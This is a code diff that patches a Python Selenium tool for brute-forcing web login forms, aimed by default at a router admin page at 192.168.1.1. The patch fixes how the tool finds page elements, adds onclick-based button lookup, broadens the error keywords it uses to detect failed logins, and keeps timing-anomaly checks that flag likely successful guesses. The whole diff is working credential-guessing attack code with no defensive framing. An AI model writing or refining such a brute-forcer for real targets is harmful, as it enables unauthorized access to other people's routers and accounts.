@@ -52,23 +52,29 @@ def find_element_with_fallbacks(driver, element_info):
     3. By CSS selector
     4. By XPath with contains
     """
-    by_type, value = element_info
-    
+    # Handle both tuple (by, value) and dict formats
+    if isinstance(element_info, dict):
+        by_type = element_info.get("by", By.ID)
+        value = element_info.get("value", "")
+        onclick_value = element_info.get("onclick", None)
+    else:
+        by_type, value = element_info
+        onclick_value = None
+
     # Try the primary method first
     try:
         return driver.find_element(by_type, value)
     except NoSuchElementException:
         pass
-    
+
     # Try by onclick attribute
-    try:
-        if "onclick" in element_info:
-            onclick_value = element_info["onclick"]
+    if onclick_value:
+        try:
             xpath = f"//*[@onclick='{onclick_value}']"
             return driver.find_element(By.XPATH, xpath)
-    except (NoSuchElementException, KeyError):
-        pass
-    
+        except NoSuchElementException:
+            pass
+
     # Try generic selectors as fallbacks
     fallback_methods = [
         # Try by any attribute containing the value
@@ -85,13 +91,13 @@ def find_element_with_fallbacks(driver, element_info):
         (By.XPATH, "//input[@value='Login']"),
         (By.XPATH, "//input[@value='Sign In']")
     ]
-    
+
     for method, selector in fallback_methods:
         try:
             return driver.find_element(method, selector)
         except NoSuchElementException:
             continue
-            
+
     # If we can't find the element, raise an exception
     raise NoSuchElementException(f"Element with '{value}' not found using any method")
 
@@ -138,21 +144,21 @@ def brute(username, password, combinations_tested, total_combinations, driver, u
         time.sleep(2)
 
         driver_lower_content = driver.page_source.lower()
-        
+
         # Check for successful login
         success = not any(item in driver_lower_content for item in expression)
-        
+
         # Check for unusual response time that may indicate success
         time_anomaly = False
         if len(response_times) >= 10:
             std_dev = statistics.stdev(response_times[-10:-1])  # Exclude the current one
             mean_time = statistics.mean(response_times[-10:-1])
-            
+
             # If current response time differs significantly from the mean
             if abs(response_time - mean_time) > (2 * std_dev):
                 time_anomaly = True
                 print(colored_print(f"\n[!] Response time anomaly detected: {response_time:.2f}s (avg: {mean_time:.2f}s)", YELLOW))
-        
+
         if success:
             print("\nBrute Forcing...")
             print("[+] Username: ", username)
@@ -167,9 +173,9 @@ def brute(username, password, combinations_tested, total_combinations, driver, u
             print(f"[+] Response Time: {response_time:.2f}s (Average: {avg_time:.2f}s)")
         else:
             print(f"Login failed. Response time: {response_time:.2f}s")
-            
+
             # Debug: Show what expressions were found
-            found_items = [item.decode() for item in expression if item in driver_lower_content.encode()]
+            found_items = [item for item in expression if item in driver_lower_content]
             if found_items:
                 print(f"Error messages found: {', '.join(found_items)}")
             
@@ -190,7 +196,7 @@ def main():
     url = get_user_input('http://192.168.1.1', "Router's ip (default: http://192.168.1.1) : ", RESET)
     print("\r")
 
-    expression = {b"error", b"incorrect", b"failure", b"try", b"again", b"invalid"}  # Add your own error messages here
+    expression = {"error", "incorrect", "failure", "try", "again", "invalid", "upgrade", "outdated", "browser", "denied", "unauthorized"}  # Add your own error messages here
 
     # Get element information for username
     print(colored_print("USERNAME ELEMENT CONFIGURATION", YELLOW))
@@ -225,11 +231,12 @@ def main():
     password_element_info = (element_types.get(password_element_type, By.ID), p_word)
     
     # Create button element info with optional onclick
-    button_element_info = (element_types.get(button_element_type, By.ID), button)
     if button_element_type == "o":
         button_element_info = (By.XPATH, f"//*[@onclick='{button_onclick}']")
-        button_element_info = dict(button_element_info)
-        button_element_info["onclick"] = button_onclick
+        # Store onclick value for fallback finder
+        button_element_info = {"by": By.XPATH, "value": f"//*[@onclick='{button_onclick}']", "onclick": button_onclick}
+    else:
+        button_element_info = (element_types.get(button_element_type, By.ID), button)
 
     options = Options()
     options.headless = True
